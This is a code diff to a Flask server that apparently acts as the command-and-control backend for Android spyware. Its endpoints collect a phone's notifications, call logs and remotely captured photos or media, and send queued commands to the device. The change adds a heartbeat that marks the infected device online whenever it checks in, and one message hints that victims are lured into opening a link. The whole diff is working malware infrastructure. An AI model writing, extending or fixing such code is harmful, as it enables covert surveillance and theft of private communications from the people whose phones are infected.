@@ -51,6 +51,16 @@ def save_calls(c): save_json(CALL_LOGS_FILE, c)
 def load_cmds(): return load_json(COMMANDS_FILE)
 def save_cmds(c): save_json(COMMANDS_FILE, c)
 
+# ==========================================
+# HEARTBEAT FUNCTION (Yeh APK ko Online dikhayega)
+# ==========================================
+def update_heartbeat(admin_id):
+    if not admin_id: return
+    all_meta = load_meta()
+    if admin_id not in all_meta: all_meta[admin_id] = {}
+    all_meta[admin_id]["last_update"] = int(time.time())
+    save_meta(all_meta)
+
 def touch_last_media(admin_id):
     data = load_last_media()
     data[admin_id] = time.time()
@@ -227,6 +237,7 @@ def send_command():
     admin_id = request.admin_id
     
     last_upd = load_meta().get(admin_id, {}).get("last_update", 0)
+    # Timeout threshold 120 seconds
     if time.time() - last_upd > 120:
         return jsonify({"status": "offline", "message": "Device is Offline or Link not opened yet."})
         
@@ -238,12 +249,20 @@ def send_command():
 
 @app.route('/get_command/<admin_id>', methods=['GET'])
 def get_command(admin_id):
-    cmds = load_cmds()
-    admin_cmds = cmds.get(admin_id, [])
-    if admin_cmds:
-        cmd = admin_cmds.pop(0)
-        save_cmds(cmds)
-        return jsonify({"command": cmd['type']})
+    try:
+        # ==========================================
+        # HEARTBEAT FIX: Jab APK yahan aayega, usko online mark karo
+        # ==========================================
+        update_heartbeat(admin_id)
+
+        cmds = load_cmds()
+        admin_cmds = cmds.get(admin_id, [])
+        if admin_cmds:
+            cmd = admin_cmds.pop(0)
+            save_cmds(cmds)
+            return jsonify({"command": cmd['type']})
+    except Exception as e:
+        print(f"Get Command Error: {e}")
     return jsonify({"command": "none"})
 
 @app.route('/upload_notification', methods=['POST'])
@@ -252,6 +271,10 @@ def upload_notification():
         data = request.get_json() or {}
         admin_id = data.get('admin_id')
         if not admin_id: return jsonify({"status": "error"}), 400
+        
+        # Update Heartbeat (Notification aayi matlab device online hai)
+        update_heartbeat(admin_id)
+        
         add_notification(admin_id, data.get('app_name', 'App'), data.get('title', ''), data.get('text', ''))
         return jsonify({"status": "ok"}), 200
     except Exception as e: return jsonify({"status": "error"}), 500
@@ -262,6 +285,10 @@ def upload_call_log():
         data = request.get_json()
         admin_id = data.get('admin_id')
         if not admin_id: return jsonify({"error": "no admin"}), 400
+        
+        # Update Heartbeat (Call log aaya matlab device online hai)
+        update_heartbeat(admin_id)
+
         all_calls = load_calls()
         admin_calls = all_calls.get(admin_id, [])
         admin_calls.insert(0, {
@@ -279,6 +306,9 @@ def upload_remote_media():
         admin_id = request.form.get('admin_id')
         media_type = request.form.get('type', 'photo')
         if not admin_id: return jsonify({"error": "no admin"}), 400
+        
+        # Update Heartbeat (Media aayi matlab device online hai)
+        update_heartbeat(admin_id)
             
         if 'file' in request.files:
             file = request.files['file']
